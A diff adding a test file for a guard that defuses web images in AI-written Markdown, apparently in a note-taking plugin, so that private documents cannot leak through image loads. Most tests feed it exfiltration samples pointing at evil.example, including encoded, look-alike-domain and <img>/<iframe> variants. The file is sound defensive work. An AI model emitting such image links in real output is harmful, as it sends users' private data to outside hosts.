@@ -1,0 +1,94 @@
+// A web picture in AI Markdown from a run that held private documents: only given, YouTube, plain Wikimedia or vault pictures stay.
+const { test } = require('node:test');
+const assert = require('node:assert/strict');
+const { loadSource } = require('./support-replay.cjs');
+
+const { mediaGiven, guardGivenMedia } = loadSource(`export * from './ai/markdown-neutralize';`, { obsidian: {} });
+const GIVEN = mediaGiven(['A note with ![g](https://given.example/pic.png?v=1) and <img src="https://given.example/t.png"> inside.']);
+const guard = (text, old) => guardGivenMedia(text, GIVEN, old);
+const ESC = '\\![';
+
+test('a web picture with an address nobody gave is written as text', () => {
+  assert.equal(guard('![x](https://evil.example/?q=PRIVATE)'), `${ESC}x](https://evil.example/?q=PRIVATE)`);
+  assert.equal(guard('a ![x](<https://evil.example/?q=P Q>) b'), `a ${ESC}x](<https://evil.example/?q=P Q>) b`);
+  assert.equal(guard('![x](//evil.example/?q=P)'), `${ESC}x](//evil.example/?q=P)`);
+});
+
+test('reference style, multi-line, entity-encoded and data pictures are written as text', () => {
+  assert.equal(guard('![x][r]\n\n[r]: https://evil.example/?q=P'), `${ESC}x][r]\n\n[r]: https://evil.example/?q=P`);
+  assert.equal(guard('![x](\nhttps://evil.example/?q=P)'), `${ESC}x](\nhttps://evil.example/?q=P)`);
+  assert.equal(guard('![x](https&#58;//evil.example/?q=P)'), `${ESC}x](https&#58;//evil.example/?q=P)`);
+  assert.equal(guard('![x](https\\://evil.example/?q=P)'), `${ESC}x](https\\://evil.example/?q=P)`);
+  assert.equal(guard('![x](data:image/png;base64,AAAA)'), `${ESC}x](data:image/png;base64,AAAA)`);
+  assert.equal(guard('![a\nb](https://given.example/pic.png?v=1)'), `${ESC}a\nb](https://given.example/pic.png?v=1)`);
+});
+
+test('a picture inside a picture, and one after an escaped backslash, are judged each', () => {
+  assert.equal(guard('![a ![b](https://evil.example/?q=P)](https://evil.example/2)'), `${ESC}a ${ESC}b](https://evil.example/?q=P)](https://evil.example/2)`);
+  assert.equal(guard('\\\\![x](https://evil.example/?q=P)'), `\\\\${ESC}x](https://evil.example/?q=P)`);
+  assert.equal(guard('\\![x](https://evil.example/?q=P)'), '\\![x](https://evil.example/?q=P)');
+  assert.equal(guard('[![x](https://evil.example/?q=P)](https://given.example/pic.png?v=1)'), `[${ESC}x](https://evil.example/?q=P)](https://given.example/pic.png?v=1)`);
+});
+
+test('a given address, a vault picture, a local embed, plain Wikimedia and YouTube stay', () => {
+  const kept = [
+    '![g](https://given.example/pic.png?v=1)',
+    '![g](<https://given.example/pic.png?v=1> "t")',
+    '![v](attachments/a.png)',
+    '![v](<attachments/a b.png>)',
+    '![v|200](Q&A.png)',
+    '![[local.png]]',
+    '![[local.png|300]]',
+    '![w](https://upload.wikimedia.org/wikipedia/commons/thumb/a/ab/F.jpg/1280px-F.jpg)',
+    '![y](https://www.youtube.com/watch?v=dQw4w9WgXcQ)',
+    '<img src="https://given.example/t.png">'
+  ];
+  for (const text of kept) assert.equal(guard(text), text);
+  const original = 'https://upload.wikimedia.org/wikipedia/commons/a/ab/F.jpg';
+  assert.equal(mediaGiven([`![w](${original})`]).has('https://upload.wikimedia.org/wikipedia/commons/thumb/a/ab/F.jpg/1280px-F.jpg'), true);
+});
+
+test('Wikimedia look-alikes and Wikimedia with a query, fragment, credentials or port are written as text', () => {
+  for (const url of [
+    'https://upload.wikimedia.org.evil.example/a.png',
+    'https://upload.wikimedia.org@evil.example/a.png',
+    'https://upload.wikimedia.org:444/a.png',
+    'https://user:pw@upload.wikimedia.org/a.png',
+    'https://upload.wikimedia.org/a.png?q=PRIVATE',
+    'https://upload.wikimedia.org/a.png#PRIVATE',
+    'http://upload.wikimedia.org/a.png',
+    'https://www.youtube.com.evil.example/watch?v=dQw4w9WgXcQ'
+  ])
+    assert.equal(guard(`![x](${url})`), `${ESC}x](${url})`, url);
+});
+
+test('a web wiki embed becomes a link', () => {
+  assert.equal(guard('![[https://evil.example/?q=P|alt]]'), '[alt](https://evil.example/?q=P)');
+});
+
+test('a loading tag stays only when the same tag is in the material', () => {
+  assert.equal(guard('<img src="https://evil.example/?q=P">'), '<\u200bimg src="https://evil.example/?q=P">');
+  assert.equal(guard('<IMG src=https://evil.example/?q=P>'), '<\u200bIMG src=https://evil.example/?q=P>');
+  assert.equal(guard('<iframe src="https://evil.example/?q=P"></iframe>'), '<\u200biframe src="https://evil.example/?q=P"></iframe>');
+  assert.equal(guard('<img src="https://given.example/t.png">'), '<img src="https://given.example/t.png">');
+  assert.equal(guard('<img src="https://given.example/t.png" onerror="x">'), '<\u200bimg src="https://given.example/t.png" onerror="x">');
+});
+
+test('an address only in model-made text is not given', () => {
+  const given = mediaGiven(['the user note']);
+  assert.equal(guardGivenMedia('![x](https://evil.example/?q=P)', given), `${ESC}x](https://evil.example/?q=P)`);
+  assert.equal(guardGivenMedia('![x](https://evil.example/?q=P)', new Set()), `${ESC}x](https://evil.example/?q=P)`);
+});
+
+test('a picture written in the old text is left alone; a swapped address or an insert after a ! is not', () => {
+  const old = 'Wow! ![x][r]\n\n![k](https://old.example/a.png)';
+  assert.equal(guard('![k](https://old.example/a.png)', old), '![k](https://old.example/a.png)');
+  assert.equal(guard('![k](https://evil.example/?q=P)', old), `${ESC}k](https://evil.example/?q=P)`);
+  assert.equal(guard('Wow![x](https://evil.example/?q=P)', 'Wow!'), `Wow${ESC}x](https://evil.example/?q=P)`);
+});
+
+test('the guard is idempotent and leaves text without pictures as it is', () => {
+  const text = 'Plain [link](https://evil.example/?q=P) and `code` ![x](https://evil.example/?q=P)';
+  assert.equal(guard(guard(text)), guard(text));
+  assert.equal(guard('No picture, a ! and [x](y).'), 'No picture, a ! and [x](y).');
+});
